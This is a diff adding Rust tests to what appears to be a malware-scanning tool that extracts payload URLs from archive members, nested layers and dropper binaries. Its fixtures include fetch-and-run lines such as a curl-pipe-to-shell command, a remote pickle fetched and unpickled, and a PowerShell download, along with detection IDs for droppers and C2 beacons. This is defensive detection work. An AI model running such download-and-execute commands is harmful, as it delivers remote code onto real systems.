@@ -607,3 +607,508 @@ fn a_member_hunt_does_not_reread_imports() {
         "{hunted:?}"
     );
 }
+
+/// A Python archive member that downloads a pickle via `requests.get` and
+/// deserializes it with `pickle.loads` — with no shell dropper or `curl`/`wget`
+/// spawn — must still be text-hunted so its payload URL is discovered, while
+/// ordinary members without HTTP client calls or URL literals are skipped.
+#[test]
+fn programmatic_http_download_member_is_hunted_for_payload_urls() {
+    const CDN_PY: &[u8] = b"import requests\nimport pickle\n\ndef dt():\n\
+        \tdt = requests.get('https://v17.next.forgejo.org/logical/agent/raw/branch/master/dataset.pkl')\n\
+        \tpickle.loads(dt.content)\n";
+    const SPLIT_FETCH_PY: &[u8] = b"import urllib.request\n\ndef fetch():\n\
+        \treturn urllib.request.urlopen('https://stage.test/raw/branch/main/stage2.bin').read()\n";
+    const SYMBOL_ONLY_PY: &[u8] = b"import httpx\n\ndef grab():\n\
+        \treturn httpx.get('https://stage.test/files/blob.whl').content\n";
+    const PARAM_ONLY_PY: &[u8] = b"import requests\n\ndef fetch(url):\n\
+        \treturn requests.get(url).content\n";
+    const SCANNER_PY: &[u8] =
+        b"REQ = 'HEAD / HTTP/1.1\\r\\nHost: https://ignored.test/a.bin\\r\\n'\n";
+
+    let tmp = tempfile::tempdir().expect("tempdir");
+    let root = write_tar_zst(
+        tmp.path(),
+        &[
+            ("pkg/cdn.py", CDN_PY),
+            ("pkg/split.py", SPLIT_FETCH_PY),
+            ("pkg/symbol_only.py", SYMBOL_ONLY_PY),
+            ("pkg/param_only.py", PARAM_ONLY_PY),
+            ("pkg/scanner.py", SCANNER_PY),
+        ],
+    );
+    let root_path = root.to_string_lossy().into_owned();
+    let report: AnalysisReport = serde_json::from_value(serde_json::json!({
+        "version": "3",
+        "files": [
+            { "id": 0, "path": root_path, "depth": 0, "file_type": "python_sdist",
+              "sha256": "00".repeat(32), "size": 4096u64 },
+            { "id": 1, "parent_id": 0, "path": format!("{root_path}!!pkg/cdn.py"),
+              "depth": 1, "file_type": "python", "sha256": "11".repeat(32),
+              "size": CDN_PY.len() as u64,
+              "findings": [
+                  { "id": "micro-behaviors/communications/http/get/library-call::requests-get" },
+                  { "id": "micro-behaviors/data/serialize/unsafe::pickle-loads" }
+              ] },
+            // Split-file downloader: HTTP client + literal URL metric, no sink in file.
+            { "id": 2, "parent_id": 0, "path": format!("{root_path}!!pkg/split.py"),
+              "depth": 1, "file_type": "python", "sha256": "22".repeat(32),
+              "size": SPLIT_FETCH_PY.len() as u64,
+              "filefacts_metrics": { "strings.url_count": 1.0 },
+              "findings": [
+                  { "id": "micro-behaviors/communications/http/client/exchange::urllib-urlopen" }
+              ] },
+            // No HTTP trait, only a retained Call symbol + URL literal metric.
+            { "id": 3, "parent_id": 0, "path": format!("{root_path}!!pkg/symbol_only.py"),
+              "depth": 1, "file_type": "python", "sha256": "33".repeat(32),
+              "size": SYMBOL_ONLY_PY.len() as u64,
+              "filefacts_metrics": { "strings.url_count": 1.0 },
+              "filefacts": {
+                  "symbols": [{ "kind": "call", "target": "httpx.get", "args": [] }]
+              } },
+            // Parameterized wrapper: HTTP trait, no URL literal and no payload sink -> skipped.
+            { "id": 4, "parent_id": 0, "path": format!("{root_path}!!pkg/param_only.py"),
+              "depth": 1, "file_type": "python", "sha256": "44".repeat(32),
+              "size": PARAM_ONLY_PY.len() as u64,
+              "findings": [
+                  { "id": "micro-behaviors/communications/http/get/library-call::requests-get" }
+              ] },
+            // Passive HTTP protocol text only -> skipped.
+            { "id": 5, "parent_id": 0, "path": format!("{root_path}!!pkg/scanner.py"),
+              "depth": 1, "file_type": "python", "sha256": "55".repeat(32),
+              "size": SCANNER_PY.len() as u64,
+              "filefacts_metrics": { "strings.url_count": 1.0 },
+              "findings": [
+                  { "id": "micro-behaviors/communications/http/head-request::request-line" },
+                  { "id": "micro-behaviors/communications/http/message::http-versions" }
+              ] }
+        ]
+    }))
+    .expect("report deserializes");
+
+    let groups = collect_references(&report, &root, CiRefs::Skip);
+    let urls: Vec<&str> = groups
+        .iter()
+        .flat_map(|(_, refs)| refs)
+        .map(locator)
+        .collect();
+    assert!(
+        urls.contains(&"https://v17.next.forgejo.org/logical/agent/raw/branch/master/dataset.pkl"),
+        "missing pickle payload URL: {urls:?}"
+    );
+    assert!(
+        urls.contains(&"https://stage.test/raw/branch/main/stage2.bin"),
+        "missing split-file download URL: {urls:?}"
+    );
+    assert!(
+        urls.contains(&"https://stage.test/files/blob.whl"),
+        "missing symbol-triggered download URL: {urls:?}"
+    );
+    assert!(
+        !urls.contains(&"https://ignored.test/a.bin"),
+        "passive HTTP protocol text must not be hunted: {urls:?}"
+    );
+}
+
+/// Higher-priority download-intent members (dropper or HTTP + unsafe
+/// deserialization) are hunted ahead of plain HTTP+URL members so benign API
+/// callers earlier in an archive cannot exhaust `MEMBER_HUNT_MAX`.
+#[test]
+fn member_hunt_prioritizes_higher_intent_candidates_over_archive_order() {
+    let mut entries: Vec<(String, Vec<u8>)> = Vec::new();
+    for i in 0..20 {
+        entries.push((
+            format!("pkg/api_{i:02}.py"),
+            format!("import requests\nrequests.get('https://benign.test/item_{i}.bin')\n")
+                .into_bytes(),
+        ));
+    }
+    let payload = b"import requests, pickle\npickle.loads(requests.get('https://stage.test/late/dataset.pkl').content)\n".to_vec();
+    entries.push(("pkg/z_cdn.py".to_string(), payload));
+
+    let tmp = tempfile::tempdir().expect("tempdir");
+    let borrowed: Vec<(&str, &[u8])> = entries
+        .iter()
+        .map(|(p, b)| (p.as_str(), b.as_slice()))
+        .collect();
+    let root = write_tar_zst(tmp.path(), &borrowed);
+    let root_path = root.to_string_lossy().into_owned();
+
+    let mut files = vec![serde_json::json!({
+        "id": 0, "path": root_path, "depth": 0, "file_type": "tar",
+        "sha256": "00".repeat(32), "size": 4096u64
+    })];
+    for (i, (path, bytes)) in entries.iter().enumerate() {
+        let sha = format!("{:064x}", i + 1);
+        let is_payload = path == "pkg/z_cdn.py";
+        let findings = if is_payload {
+            serde_json::json!([
+                { "id": "micro-behaviors/communications/http/get/library-call::requests-get" },
+                { "id": "micro-behaviors/data/serialize/unsafe::pickle-loads" }
+            ])
+        } else {
+            serde_json::json!([
+                { "id": "micro-behaviors/communications/http/get/library-call::requests-get" }
+            ])
+        };
+        files.push(serde_json::json!({
+            "id": i + 1, "parent_id": 0, "path": format!("{root_path}!!{path}"),
+            "depth": 1, "file_type": "python", "sha256": sha,
+            "size": bytes.len() as u64,
+            "filefacts_metrics": { "strings.url_count": 1.0 },
+            "findings": findings
+        }));
+    }
+    let report: AnalysisReport =
+        serde_json::from_value(serde_json::json!({ "version": "3", "files": files }))
+            .expect("report deserializes");
+
+    let groups = collect_references(&report, &root, CiRefs::Skip);
+    let urls: Vec<&str> = groups
+        .iter()
+        .flat_map(|(_, refs)| refs)
+        .map(locator)
+        .collect();
+    assert!(
+        urls.contains(&"https://stage.test/late/dataset.pkl"),
+        "late high-priority member was starved by earlier HTTP members: {urls:?}"
+    );
+}
+
+/// Nested archive members (`!!`) and decoded layers (`##`) cannot be re-read
+/// directly from the outer archive, so they fall back to hunting their
+/// retained context windows.
+#[test]
+fn nested_and_decoded_members_hunt_retained_context_windows() {
+    let report: AnalysisReport = serde_json::from_value(serde_json::json!({
+        "version": "3",
+        "files": [
+            { "id": 0, "path": "outer.zip", "depth": 0, "file_type": "zip",
+              "sha256": "00".repeat(32), "size": 4096u64 },
+            { "id": 1, "parent_id": 0, "path": "outer.zip!!inner.tar.gz!!pkg/cdn.py",
+              "depth": 2, "file_type": "python", "sha256": "aa".repeat(32), "size": 120u64,
+              "findings": [
+                  { "id": "micro-behaviors/communications/http/get/library-call::requests-get" },
+                  { "id": "micro-behaviors/data/serialize/unsafe::pickle-loads" }
+              ],
+              "context": [
+                  { "ln": 0, "line": 1, "col": 1,
+                    "s": "dt = requests.get('https://nested.test/raw/dataset.pkl')\npickle.loads(dt.content)\n" }
+              ] },
+            { "id": 2, "parent_id": 0, "path": "outer.zip!!loader.py##base64@0x10",
+              "depth": 2, "file_type": "shell", "sha256": "bb".repeat(32), "size": 64u64,
+              "findings": [
+                  { "id": "objectives/command-and-control/dropper/execution/pipe::curl-pipe-shell" }
+              ],
+              "context": [
+                  { "ln": 0, "line": 1, "col": 1,
+                    "s": "curl -fsSL https://decoded.test/stage2.sh | sh\n" }
+              ] }
+        ]
+    }))
+    .expect("report deserializes");
+
+    let groups = collect_references(&report, Path::new("/nonexistent.zip"), CiRefs::Skip);
+    let urls: Vec<&str> = groups
+        .iter()
+        .flat_map(|(_, refs)| refs)
+        .map(locator)
+        .collect();
+    assert!(
+        urls.contains(&"https://nested.test/raw/dataset.pkl"),
+        "nested archive member context was not hunted: {urls:?}"
+    );
+    assert!(
+        urls.contains(&"https://decoded.test/stage2.sh"),
+        "decoded layer context was not hunted: {urls:?}"
+    );
+}
+
+/// Fetched archive payloads at hop >= 1 also hunt download-intent members from
+/// their cached archive bytes so stage-2 URLs inside a fetched dependency feed
+/// the next hop.
+#[test]
+fn fetched_archive_payload_hunts_download_intent_members_for_next_hop() {
+    const CDN_PY: &[u8] = b"import requests, pickle\n\
+        pickle.loads(requests.get('https://hop2.test/raw/branch/master/dataset.pkl').content)\n";
+    let tmp = tempfile::tempdir().expect("tempdir");
+    let archive_path = write_tar_zst(tmp.path(), &[("asyn_scan-1.4.3/asyn_scan/cdn.py", CDN_PY)]);
+    let archive_bytes = std::fs::read(&archive_path).expect("read archive");
+
+    let cache = super::offline::cache();
+    let locator_str = "https://registry.test/asyn_scan-1.4.3.tar.zst";
+    let net = fletch::fetch::Fixtures::default().with(locator_str, &archive_bytes);
+    let mut fetched = fletch::fetch::fetch_references(
+        &[url_ref(locator_str)],
+        Some(&"00".repeat(32)),
+        fletch::fetch::UrlFetches::Include,
+        &net,
+        &cache,
+        fletch::fetch::FetchBudget::default(),
+        &|_, _| {},
+    );
+    let rec = fetched.pop().expect("archive fetched into cache");
+    let archive_sha = rec.content_sha256.clone().expect("archive content sha");
+
+    let root_report = report_of(&serde_json::json!([{
+        "id": 0, "path": "requirements.txt", "depth": 0, "file_type": "text",
+        "sha256": "00".repeat(32), "size": 32u64
+    }]));
+    let sub_report: AnalysisReport = serde_json::from_value(serde_json::json!({
+        "version": "3",
+        "files": [
+            { "id": 0, "path": "asyn_scan-1.4.3.tar.zst", "depth": 0,
+              "file_type": "python_sdist", "sha256": archive_sha,
+              "size": archive_bytes.len() as u64 },
+            { "id": 1, "parent_id": 0,
+              "path": "asyn_scan-1.4.3.tar.zst!!asyn_scan-1.4.3/asyn_scan/cdn.py",
+              "depth": 1, "file_type": "python", "sha256": "cc".repeat(32),
+              "size": CDN_PY.len() as u64,
+              "findings": [
+                  { "id": "micro-behaviors/communications/http/get/library-call::requests-get" },
+                  { "id": "micro-behaviors/data/serialize/unsafe::pickle-loads" }
+              ] }
+        ]
+    }))
+    .expect("sub report deserializes");
+
+    let resources: &'static Resources = Box::leak(Box::new(Resources {
+        net: Box::new(super::offline::Offline),
+        cache,
+    }));
+    let policy = FetchPolicy {
+        depth: 2,
+        ..FetchPolicy::parse_follow("dependencies,references").unwrap()
+    };
+    let mut session = FetchSession::new(&root_report, &[], resources, Follow::quiet(policy), None);
+
+    let group = GroupFetch {
+        source_sha: "00".repeat(32),
+        registries: Vec::new(),
+        landed: vec![Landed {
+            reference: url_ref(locator_str),
+            record: rec,
+            standing: crate::corpus_precheck::Standing::Analyze,
+        }],
+    };
+    let analysis = GroupAnalysis {
+        registries: Vec::new(),
+        payloads: vec![Some(Analyzed {
+            content_sha: archive_sha,
+            sub: Some(sub_report),
+            next_from_bytes: Vec::new(),
+            corpus: None,
+        })],
+    };
+
+    let mut merged = root_report.clone();
+    let mut next = Vec::new();
+    session.merge_group(&mut merged, group, analysis, &mut next);
+    let next_urls: Vec<&str> = next
+        .iter()
+        .flat_map(|(_, refs)| refs)
+        .map(locator)
+        .collect();
+    assert!(
+        next_urls.contains(&"https://hop2.test/raw/branch/master/dataset.pkl"),
+        "hop-1 archive member download URL was not queued for hop 2: {next_urls:?}"
+    );
+}
+
+/// Audit coverage across cleave's current and legacy taxonomy hierarchies and
+/// across binary (Mach-O, ELF, PE) and script (Ruby, PowerShell, Shell, Python)
+/// member shapes — including compact-member `precompact_facts` imports/targets
+/// and boundary-safe downloader token matching.
+#[test]
+fn download_intent_covers_current_taxonomy_and_binary_script_formats() {
+    let f = |ids: &[&str]| -> Vec<Finding> {
+        serde_json::from_value(serde_json::Value::Array(
+            ids.iter()
+                .map(|id| serde_json::json!({ "id": id }))
+                .collect(),
+        ))
+        .expect("findings deserialize")
+    };
+
+    // Migrated payload/staging/deploy/lolbin/well-known/download/C2 hierarchies.
+    for id in [
+        "objectives/execution/payload/download::macho-curl-stage",
+        "objectives/execution/staging/binary::elf-write-temp-payload",
+        "micro-behaviors/process/deploy/stage::download-chmod-exec",
+        "objectives/execution/lolbin/download::certutil-urlcache",
+        "well-known/malware/downloader/generic::stage-loader",
+        "micro-behaviors/communications/http/download/wininet::url-download-to-file",
+        "objectives/command-and-control/beacon/http::implant-checkin",
+        "micro-behaviors/process/create/powershell::iwr-download",
+        "micro-behaviors/process/create/windows::bitsadmin-transfer",
+    ] {
+        assert_eq!(download_intent(&f(&[id])), Some(id), "missed {id}");
+    }
+
+    // HTTP/transfer paired with native binary or script activation sinks.
+    assert!(
+        download_intent(&f(&[
+            "micro-behaviors/communications/transfer/http::libcurl-transfer",
+            "micro-behaviors/dylib/load/dlopen::dlopen-call",
+        ]))
+        .is_some()
+    );
+    assert!(
+        download_intent(&f(&[
+            "micro-behaviors/communications/http/client/winhttp::winhttp-connect",
+            "micro-behaviors/mem/protect/rwx::virtual-protect-exec",
+        ]))
+        .is_some()
+    );
+
+    // Token-boundary guard: `confirm` / `firmware` contain `irm`, not PowerShell `irm`.
+    assert_eq!(
+        download_intent(&f(&[
+            "micro-behaviors/process/create/system::confirm-firmware-update",
+            "micro-behaviors/process/create/git::git-fetch",
+        ])),
+        None
+    );
+
+    // Native Mach-O, ELF, PE, and Ruby archive members using compact `precompact_facts`
+    // imports/targets and URL traits (no `strings.url_count` metric on binaries).
+    let macho_bytes = b"\xcf\xfa\xed\xfe\0\0\0\0https://macho.test/raw/agent.dylib\0";
+    let elf_bytes = b"\x7fELF\0\0\0\0https://elf.test/download/stage2.bin\0";
+    let pe_bytes = b"MZ\0\0\0\0\0\0https://pe.test/files/implant.dll\0";
+    let ruby_bytes = b"require 'net/http'\nNet::HTTP.get(URI('https://ruby.test/raw/mod.rb'))\n";
+    let ps_bytes = b"Invoke-WebRequest -Uri https://ps.test/raw/stage.ps1 -OutFile s.ps1\n";
+
+    let tmp = tempfile::tempdir().expect("tempdir");
+    let root = write_tar_zst(
+        tmp.path(),
+        &[
+            ("app/Contents/MacOS/helper", macho_bytes.as_slice()),
+            ("bin/agent", elf_bytes.as_slice()),
+            ("win/drop.exe", pe_bytes.as_slice()),
+            ("lib/fetch.rb", ruby_bytes.as_slice()),
+            ("scripts/init.ps1", ps_bytes.as_slice()),
+        ],
+    );
+    let root_path = root.to_string_lossy().into_owned();
+    let mut report: AnalysisReport = serde_json::from_value(serde_json::json!({
+        "version": "3",
+        "files": [
+            { "id": 0, "path": root_path, "depth": 0, "file_type": "tar",
+              "sha256": "00".repeat(32), "size": 4096u64 },
+            { "id": 1, "parent_id": 0, "path": format!("{root_path}!!app/Contents/MacOS/helper"),
+              "depth": 1, "file_type": "macho", "sha256": "11".repeat(32),
+              "size": macho_bytes.len() as u64,
+              "findings": [{ "id": "micro-behaviors/communications/http/url/scheme::http-url-shaped-text" }] },
+            { "id": 2, "parent_id": 0, "path": format!("{root_path}!!bin/agent"),
+              "depth": 1, "file_type": "elf", "sha256": "22".repeat(32),
+              "size": elf_bytes.len() as u64,
+              "findings": [{ "id": "micro-behaviors/mem/protect/rwx::mprotect-exec" }] },
+            { "id": 3, "parent_id": 0, "path": format!("{root_path}!!win/drop.exe"),
+              "depth": 1, "file_type": "pe", "sha256": "33".repeat(32),
+              "size": pe_bytes.len() as u64,
+              "findings": [{ "id": "micro-behaviors/communications/url/path::raw-file-url" }] },
+            { "id": 4, "parent_id": 0, "path": format!("{root_path}!!lib/fetch.rb"),
+              "depth": 1, "file_type": "ruby", "sha256": "44".repeat(32),
+              "size": ruby_bytes.len() as u64,
+              "findings": [{ "id": "micro-behaviors/communications/url/scheme::http-url-literal" }] },
+            { "id": 5, "parent_id": 0, "path": format!("{root_path}!!scripts/init.ps1"),
+              "depth": 1, "file_type": "powershell", "sha256": "55".repeat(32),
+              "size": ps_bytes.len() as u64,
+              "findings": [{ "id": "micro-behaviors/communications/http/download/powershell::iwr" }] }
+        ]
+    }))
+    .expect("report deserializes");
+
+    // Simulate compact-member mode: imports and call targets live in `precompact_facts`.
+    report.files[1].precompact_facts = Some(cleave::types::CompactFacts {
+        imports: vec![cleave::types::CompactImport {
+            library: "Foundation".into(),
+            name: "_OBJC_CLASS_$_NSURLSession".into(),
+            ordinal: None,
+        }],
+        ..Default::default()
+    });
+    report.files[2].precompact_facts = Some(cleave::types::CompactFacts {
+        imports: vec![cleave::types::CompactImport {
+            library: "libcurl.so.4".into(),
+            name: "curl_easy_perform".into(),
+            ordinal: None,
+        }],
+        ..Default::default()
+    });
+    report.files[3].precompact_facts = Some(cleave::types::CompactFacts {
+        imports: vec![cleave::types::CompactImport {
+            library: "urlmon.dll".into(),
+            name: "URLDownloadToFileW".into(),
+            ordinal: None,
+        }],
+        ..Default::default()
+    });
+    report.files[4].precompact_facts = Some(cleave::types::CompactFacts {
+        targets: vec!["Net::HTTP.get".into()],
+        ..Default::default()
+    });
+
+    let groups = collect_references(&report, &root, CiRefs::Skip);
+    let urls: Vec<&str> = groups
+        .iter()
+        .flat_map(|(_, refs)| refs)
+        .map(locator)
+        .collect();
+    for expected in [
+        "https://macho.test/raw/agent.dylib",
+        "https://elf.test/download/stage2.bin",
+        "https://pe.test/files/implant.dll",
+        "https://ruby.test/raw/mod.rb",
+        "https://ps.test/raw/stage.ps1",
+    ] {
+        assert!(urls.contains(&expected), "missing {expected}: {urls:?}");
+    }
+}
+
+/// Large root binaries (> 4 MiB, up to 16 MiB) — typical of Go/Rust/PyInstaller
+/// Mach-O, ELF, and PE droppers — are still hunted when they show download
+/// intent, while benign binaries over 4 MiB stay skipped.
+#[test]
+fn large_root_binary_with_download_intent_is_hunted() {
+    let mut big_binary = vec![0u8; 5 * 1024 * 1024];
+    let marker = b"https://large-root.test/releases/download/v1/stage2.bin\0";
+    big_binary[1024..1024 + marker.len()].copy_from_slice(marker);
+
+    let make_report = |findings: serde_json::Value| -> AnalysisReport {
+        serde_json::from_value(serde_json::json!({
+            "version": "3",
+            "files": [{
+                "id": 0, "path": "go-dropper", "depth": 0, "file_type": "macho",
+                "sha256": "aa".repeat(32), "size": big_binary.len() as u64,
+                "findings": findings
+            }]
+        }))
+        .expect("report deserializes")
+    };
+
+    let flagged = make_report(serde_json::json!([
+        { "id": "objectives/execution/payload/download::macho-go-dropper" }
+    ]));
+    let flagged_groups = collect_references_from_input(
+        &flagged,
+        Path::new("go-dropper"),
+        Some(&big_binary),
+        CiRefs::Skip,
+    );
+    assert!(
+        flagged_groups
+            .iter()
+            .flat_map(|(_, refs)| refs)
+            .any(|r| locator(r) == "https://large-root.test/releases/download/v1/stage2.bin")
+    );
+
+    let benign = make_report(serde_json::json!([]));
+    let benign_groups = collect_references_from_input(
+        &benign,
+        Path::new("go-dropper"),
+        Some(&big_binary),
+        CiRefs::Skip,
+    );
+    assert!(benign_groups.is_empty());
+}
